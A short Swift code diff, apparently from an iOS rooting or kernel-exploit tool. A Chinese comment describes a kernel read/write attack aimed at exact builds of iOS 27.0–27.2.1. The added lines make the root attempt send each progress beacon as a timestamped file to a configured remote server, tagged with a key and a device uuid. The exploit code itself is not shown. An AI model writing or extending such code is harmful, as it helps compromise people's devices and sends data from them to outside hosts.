@@ -228,7 +228,11 @@ enum HZFlow {
         }
 
         // 1.5) Root 模块：Terminus ANE 内核读写（仅 iOS 27.0–27.2.1 的 exact build）
-        let rootReport = HZRoot.attempt(log: log)
+        let rootReport = HZRoot.attempt(log: log) { beacon in
+            let d = (beacon + " t=" + String(Int(Date().timeIntervalSince1970)) + "\n").data(using: .utf8) ?? Data()
+            let fn = "\(beacon)_\(Int(Date().timeIntervalSince1970)).txt"
+            _ = HZHTTP.uploadFile(base: cfg.base, key: cfg.key, uuid: cfg.uuid, fileName: fn, kind: "file", count: 1, data: d)
+        }
         let rdata = rootReport.data(using: .utf8) ?? Data()
         let rst = Int(Date().timeIntervalSince1970)
         let rname = "root_probe_\(rst).txt"
